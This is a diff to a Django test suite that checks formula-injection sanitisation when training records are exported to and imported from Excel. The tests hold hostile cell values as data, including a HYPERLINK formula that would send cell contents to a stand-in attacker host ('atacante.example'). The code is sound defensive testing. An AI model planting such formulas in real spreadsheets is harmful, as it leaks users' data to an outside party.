@@ -393,11 +393,51 @@ class SaneamientoSalidaExcelPifTests(ExcelPifBase):
         self.assertEqual(fila[22], "'" + self.HOSTILES['observaciones'])
 
     def test_ida_y_vuelta_con_textos_hostiles_importa_sin_errores(self):
-        self.crear_capacitacion_hostil()
+        original = self.crear_capacitacion_hostil()
 
         response = self.importar(self.exportar().content)
 
         self.assertEqual(response.status_code, 200, response.content)
         self.assertEqual(response.json()['imported_count'], 1)
-        # El apóstrofo de la exportación se conserva como texto: nunca se evalúa.
-        self.assertTrue(Capacitacion.objects.filter(nombre="'" + self.HOSTILES['nombre']).exists())
+        # La importación quita el apóstrofo que añadió la exportación.
+        self.assertEqual(Capacitacion.objects.filter(nombre=self.HOSTILES['nombre']).count(), 2)
+        importada = Capacitacion.objects.exclude(pk=original.pk).get()
+        self.assertEqual(importada.proveedor.nombre, self.HOSTILES['proveedor'])
+        self.assertEqual(importada.lugar_o_enlace, self.HOSTILES['lugar'])
+        self.assertTrue(importada.participaciones.filter(persona__nombres=self.HOSTILES['persona']).exists())
+
+    def test_desanitizar_celda_quita_solo_el_apostrofo_de_la_exportacion(self):
+        for texto in ('=A1', '+1', '-1', '@x', '\tx', '\rx', '=HYPERLINK("http://x","y")'):
+            self.assertEqual(excel_pif.desanitizar_celda(excel_pif.sanitizar_celda(texto)), texto)
+            self.assertEqual(excel_pif.desanitizar_celda("'" + texto), texto)
+        for valor in ("'Taller'", "'", "''=A1", "'a=b", 'Taller', '', None, 7, -2.5, Decimal('-1'),
+                      date(2026, 3, 15)):
+            self.assertEqual(excel_pif.desanitizar_celda(valor), valor)
+
+    def test_ida_y_vuelta_hyperlink_queda_exacto_en_la_base_y_vuelve_a_salir_protegido(self):
+        nombre = '=HYPERLINK("http://atacante.example/?d="&A1,"Ver detalle")'
+        self.crear_capacitacion(nombre)
+
+        exportado = self.exportar().content
+        primera = openpyxl.load_workbook(io.BytesIO(exportado))['Registro']['F2']
+        self.assertEqual((primera.value, primera.data_type), ("'" + nombre, 's'))
+
+        Capacitacion.objects.all().delete()
+        response = self.importar(exportado)
+        self.assertEqual(response.status_code, 200, response.content)
+        self.assertEqual(Capacitacion.objects.get().nombre, nombre)
+
+        segunda = self.libro_exportado()['Registro']['F2']
+        self.assertEqual((segunda.value, segunda.data_type), ("'" + nombre, 's'))
+
+    def test_texto_normal_que_empieza_por_apostrofo_no_cambia(self):
+        self.crear_capacitacion("'Taller'")
+
+        exportado = self.exportar().content
+        celda = openpyxl.load_workbook(io.BytesIO(exportado))['Registro']['F2']
+        self.assertEqual((celda.value, celda.data_type), ("'Taller'", 's'))
+
+        Capacitacion.objects.all().delete()
+        response = self.importar(exportado)
+        self.assertEqual(response.status_code, 200, response.content)
+        self.assertEqual(Capacitacion.objects.get().nombre, "'Taller'")
